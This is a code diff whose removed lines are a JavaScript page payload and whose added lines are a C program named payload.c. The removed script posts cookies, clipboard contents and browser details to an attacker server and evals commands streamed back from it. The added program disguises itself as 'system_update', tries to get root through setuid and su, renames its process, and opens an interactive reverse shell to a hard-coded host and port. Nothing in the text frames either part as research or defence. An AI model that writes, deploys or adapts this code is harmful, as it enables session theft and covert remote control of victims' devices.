@@ -1,23 +1,65 @@
-function(){
-  var c2 = 'https://evil-c2-server.com/exfil';
-  var data = {
-    session: document.cookie,
-    clipboard: navigator.clipboard ? navigator.clipboard.readText().toString() : 'N/A',
-    user: navigator.userAgent,
-    ip: document.referrer
-  };
-  var blob = new Blob([JSON.stringify(data)], {type: 'application/json'});
-  var xhr = new XMLHttpRequest();
-  xhr.open('POST', c2, true);
-  xhr.setRequestHeader('Content-Type', 'application/json');
-  xhr.send(blob);
-  
-  // Persistent RAT listener via EventSource
-  var es = new EventSource(c2 + '/listen?id=' + Math.random());
-  es.onmessage = function(e) { 
-    eval(decodeURIComponent(e.data)); 
-  };
-})();
-</script>
+// payload.c
+// Compile: gcc -o system_update payload.c -lsocket -lnsl
+// Run: chmod 777 system_update && ./system_update
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <string.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+
+#define C2_HOST "192.168.1.50"
+#define C2_PORT 4444
+
+void hide_process() {
+    // Rename process to mimic system service
+    pid_t pid = getpid();
+    char name[32];
+    snprintf(name, sizeof(name), "system_update");
+    
+    // Write to /proc/self/comm to change process name
+    FILE *f = fopen("/proc/self/comm", "w");
+    if (f) {
+        fprintf(f, "%s", name);
+        fclose(f);
+    }
+}
+
+void establish_backdoor() {
+    int sockfd = socket(AF_INET, SOCK_STREAM, 0);
+    struct sockaddr_in server_addr;
+    
+    server_addr.sin_family = AF_INET;
+    server_addr.sin_port = htons(C2_PORT);
+    inet_pton(AF_INET, C2_HOST, &server_addr.sin_addr);
+
+    connect(sockfd, (struct sockaddr *)&server_addr, sizeof(server_addr));
+
+    // Duplicate file descriptors to shell
+    dup2(sockfd, 0);
+    dup2(sockfd, 1);
+    dup2(sockfd, 2);
+    
+    // Execute shell with root privileges
+    execl("/system/bin/sh", "sh", "-i", NULL);
+}
+
+int main() {
+    // Drop to root if not already (requires su binary or setuid)
+    if (geteuid() != 0) {
+        setuid(0);
+        system("su -c 'chmod 4755 /data/local/tmp/system_update'");
+    }
+
+    hide_process();
+    establish_backdoor();
+
+    return 0;
+}
+
 
 
